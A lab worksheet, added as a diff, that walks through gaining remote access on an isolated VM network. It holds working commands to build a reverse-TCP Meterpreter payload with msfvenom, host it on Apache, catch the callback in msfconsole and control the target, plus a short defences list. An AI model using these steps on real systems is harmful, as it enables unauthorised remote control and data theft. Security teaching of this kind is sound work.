@@ -1,0 +1,72 @@
+========================================================================
+ EXPERIMENT 10 : REMOTE ACCESS USING A METASPLOIT PAYLOAD
+========================================================================
+ What we do : make a reverse-TCP payload on Kali, host it, run it on our
+              OWN target VM, and get a remote Meterpreter session.
+ What to find: a Meterpreter session opens from the target = remote access
+              achieved; we see the C2 traffic in Wireshark.
+ Platform   : Kali (attacker) + a target VM (e.g. Windows XP/Metasploitable)
+              on the SAME isolated NAT/Host-Only network. LAB ONLY.
+========================================================================
+
+PART A - SETUP
+1. In VirtualBox, set BOTH VMs' network to the same NAT Network
+   (Settings -> Network -> NAT Network). LAB only, never a real network.
+
+2. On Kali, open a terminal:
+   ip a
+   Does  : shows Kali's IP (your LHOST, e.g. 10.0.2.7).
+   Expect: an "inet" line under eth0. Note it.
+
+PART B - BUILD + HOST PAYLOAD
+3. msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.2.7 LPORT=5555 -f exe -o payload.exe
+   Does  : builds a Windows payload that calls back to Kali.
+   Expect: "Saved as: payload.exe". (Use YOUR Kali IP for LHOST.)
+
+4. file payload.exe
+   Does  : confirms the file type.
+   Expect: "PE32 executable ... for MS Windows".
+
+5. sudo systemctl start apache2 && sudo cp payload.exe /var/www/html/
+   Does  : hosts the payload on Kali's web server.
+   Expect: no output; reachable at http://10.0.2.7/payload.exe.
+
+PART C - START THE LISTENER
+6. msfconsole
+   Does  : opens Metasploit (wait for the banner).
+   Expect: the "msf6 >" prompt.
+
+7. Type these inside msfconsole, one per line:
+      use multi/handler
+      set payload windows/meterpreter/reverse_tcp
+      set LHOST 10.0.2.7
+      set LPORT 5555
+      exploit -j
+   Does  : waits for the target to connect back.
+   Expect: "Started reverse TCP handler on 10.0.2.7:5555".
+
+PART D - RUN ON TARGET + CATCH SESSION
+8. On the TARGET VM, open a browser -> http://10.0.2.7/payload.exe
+   and run the downloaded file.
+   Does  : the target connects back to Kali.
+   Expect: in msfconsole: "Meterpreter session 1 opened".
+
+9. In msfconsole:
+      sessions -i 1
+   Does  : opens the remote shell on the target.
+   Expect: a "meterpreter >" prompt.
+
+10. meterpreter > sysinfo    (then:  dir )
+    Does  : proves remote control of the target.
+    Expect: the target's OS info and its file listing.
+            ** main screenshot **
+
+PART E - SEE C2 TRAFFIC (optional)
+11. On Kali: sudo wireshark -> capture eth0 -> filter:  tcp.port == 5555
+    Does  : shows the command-and-control traffic.
+    Expect: packets between Kali and the target on port 5555.
+
+------------------------------------------------------------------------
+ DEFENCES (for record): don't run untrusted .exe; patch systems;
+ firewall outbound connections; monitor for odd C2 traffic.
+========================================================================
